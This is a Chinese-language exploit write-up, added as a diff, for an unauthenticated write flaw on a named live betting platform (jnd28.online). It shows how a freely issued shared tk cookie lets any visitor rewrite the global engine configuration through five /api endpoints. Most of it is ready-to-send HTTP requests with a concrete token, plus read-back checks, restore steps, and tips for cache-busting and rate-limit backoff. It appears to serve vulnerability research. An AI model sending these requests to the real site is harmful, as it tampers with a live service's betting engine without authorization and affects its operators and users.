@@ -1,0 +1,98 @@
+# Zenith 飞投(jnd28.online) — 五个策略配置写接口（chase/dragon/ball/lobby/priorities）仅凭共享静态 tk 未登录改写平台全局引擎配置
+#
+# 前置阅读（同族条目，勿重复造轮子）：
+#   [593] zenith-feitou-static-tk-cookie-unauth-api —— 共享静态 tk 获取 + 全量 /api/* 读面
+#   [599] zenith-feitou-unauth-write-control-chain-and-manage-oracle —— tk 未授权写 module/toggle、tg/proxy/save + 自注册打通 /api/control
+# 本条目新增：
+#   ① tk-only 可写的策略配置 5 接口：POST /api/chase /api/dragon /api/ball /api/lobby /api/priorities
+#   ② 逐次 GET 回读证明真实落库（非仅回显）
+#   ③ isolated:false + 登录用户隔离桶对照 → tk-only 分支写的是引擎实际使用的全局(uid=1)配置；
+#      平台 mode=live、strategy base_amount=688888 场景下，全局策略被外部改写直接影响下次引擎启动后的投注节奏与顺序
+#
+# ⚠ 全部写操作有真实业务影响：测完必须把所有被改参数逐项还原（见 [9]）。
+
+== [0] 前置条件 ==
+# - 无需任何用户账号/登录态。任意访客 GET https://jnd28.online/ 即获 Set-Cookie: tk=<值>
+#   （全站共享静态令牌；示例 MJkSlDZq-KUPKGTv 为 2026-11-04 验证时值，实际现取勿硬编码）
+# - Cookie: tk=<值> 与 URL ?k=<值> 等效
+# - 验证时平台状态：mode=live、strategy base_amount=688888
+
+== [1] 任意访客免费拿到静态平台令牌 ==
+GET / HTTP/1.1
+Host: jnd28.online
+
+HTTP/1.1 200 OK
+Set-Cookie: tk=MJkSlDZq-KUPKGTv; Path=/; SameSite=Lax
+
+== [2] 未登录写全局遗漏追号阈值（threshold 20 → 22） ==
+POST /api/chase?k=MJkSlDZq-KUPKGTv HTTP/1.1
+Host: jnd28.online
+Cookie: tk=MJkSlDZq-KUPKGTv
+Content-Type: application/json
+
+{"chase":{"threshold":22}}
+
+HTTP/1.1 200 OK
+{"ok":true,"cfg":{"enabled":false,"max_steps":100,"threshold":22,...}}
+
+== [3] 回读证明已真实落库（非仅回显） ==
+GET /api/chase?k=MJkSlDZq-KUPKGTv HTTP/1.1
+Host: jnd28.online
+Cookie: tk=MJkSlDZq-KUPKGTv
+
+{"ok":true,"cfg":{...,"threshold":22,...},"nums":[...]}
+
+== [4] 同组其余策略配置接口同样未鉴权可写（isolated:false = 写全局桶） ==
+POST /api/dragon?k=<tk>  body {"dragon":{"n":4}}          → {"ok":true,"cfg":{...,"n":4}}（GET 回读 n=4）
+POST /api/ball?k=<tk>    body {"ball":{"agg_mul":4}}      → {"ok":true,"cfg":{...,"agg_mul":4},"isolated":false}（GET 回读 4）
+POST /api/lobby?k=<tk>   body {"lobby":{"agg_streak":4}}  → {"ok":true,"cfg":{...,"agg_streak":4},"isolated":false}（GET 回读 4）
+
+== [5] 未登录改写模块执行优先级（dragon/ball 对调） ==
+POST /api/priorities?k=MJkSlDZq-KUPKGTv HTTP/1.1
+Host: jnd28.online
+Cookie: tk=MJkSlDZq-KUPKGTv
+Content-Type: application/json
+
+{"items":[{"module":"lobby","priority":1},{"module":"dragon","priority":2},{"module":"ball","priority":3},{"module":"chase","priority":4}]}
+
+HTTP/1.1 200 OK
+{"ok":true,"rows":[lobby P1, dragon P2, ball P3, chase P4]}
+# GET /api/priorities?k=<tk> 回读一致
+
+== [6] 对照 A：唯一门槛就是这个公开下发的 tk（鉴权缺失而非设计） ==
+POST /api/chase HTTP/1.1          # 不带 tk、不带 k
+Host: jnd28.online
+Content-Type: application/json
+
+{"chase":{"threshold":25}}
+
+HTTP/1.1 401
+{"error":"unauthorized"}
+
+== [7] 对照 B：登录用户写的是隔离桶，tk-only 分支写的是全局引擎配置 ==
+# 以登录用户 owner(uid=24) 会话 POST /api/chase {"chase":{"threshold":33}}
+# → 用户回读 threshold=33（cfg 只含用户字段）
+# → 同刻 tk-only GET /api/chase 全局仍为 22（互不影响）
+# 另：GET /api/cfgstatus（同 tk）→ {"ok":false,"error":"请先登录"}，
+# 佐证这组接口不走登录用户配置体系；tk-only 写路径落的就是引擎实际使用的全局(uid=1)配置。
+# 结论：影响面是平台全局策略，而非"用户自己的配置"。
+
+== [8] 判据汇总（全部成立才判定本条成立） ==
+# A) 仅 Cookie tk（无任何登录态）POST 五接口均 {"ok":true} 且字段值变化
+# B) 同接口 GET 回读到新值 → 真实落库
+# C) ball/lobby 响应含 "isolated":false → 写的是全局桶
+# D) 无 tk 无 k 同请求 → 401 unauthorized（唯一门槛是公开下发的 tk）
+# E) 登录用户写 → isolated 用户桶（全局值不动）→ 影响面=全局
+
+== [9] 还原（测完必须执行，勿留残留） ==
+# POST /api/chase {"chase":{"threshold":20}} / {"dragon":{"n":3}} / {"ball":{"agg_mul":3}}
+# POST /api/lobby {"lobby":{"agg_streak":3}} / POST /api/priorities 原始顺序
+# 均 200 且回读恢复原值即还原成功
+
+== 失败常见原因 ==
+# - tk 没带或已轮换 → 必须 GET / 现取 Set-Cookie，勿硬编码旧值
+# - 不带 tk 且不带 k → 401 unauthorized 是对照预期，不是失败
+# - /api/cfgstatus 用 tk-only 得 "请先登录" 属预期（该接口仅登录用户），不代表五接口失败
+# - 登录用户复测发现"能写" → 先看 isolated 字段：写进用户隔离桶不构成全局影响
+# - CDN/反代剥离 Set-Cookie → curl -D - 看原始响应头，加随机 query 穿缓存
+# - 限速：请求间隔 ≥1.5s，遇 429 退避后继续
